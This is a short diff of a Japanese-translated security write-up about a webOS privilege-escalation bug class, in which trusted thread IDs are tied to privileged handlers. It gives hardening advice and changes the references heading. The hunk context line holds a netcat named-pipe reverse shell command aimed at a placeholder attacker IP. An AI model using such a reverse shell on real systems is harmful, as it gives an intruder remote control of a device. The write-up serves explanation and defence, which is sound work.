@@ -70,7 +70,7 @@ cat /tmp/f | /bin/sh -i 2>&1 | nc <ATTACKER-IP> 23231 > /tmp/f
 - このクラスのbugは、権限のないclient state（TIDs）から派生した値を信頼し、それらをprivilegedなsignal handlersまたはlogicに紐付けることで発生します。<sup>[[1]](#references)</sup>
 - socket上でcredentialsを強制し、message formatsを検証し、privileged operationsを外部から提供されたthread identifiersから切り離すことでhardeningします。
 
-## References
+## <span class="translation-source-anchor" id="references"></span>参考資料
 
 - [1] [楽しみのためのwebOS Jailbreak（ただの遊び）](https://ut.buglloc.com/2025/01/webos-jailbreak/)
 - [2] [LG WebOS TV Path Traversal、Authentication Bypass and Full Device Takeover（SSD Disclosure）](https://ssd-disclosure.com/lg-webos-tv-path-traversal-authentication-bypass-and-full-device-takeover/)
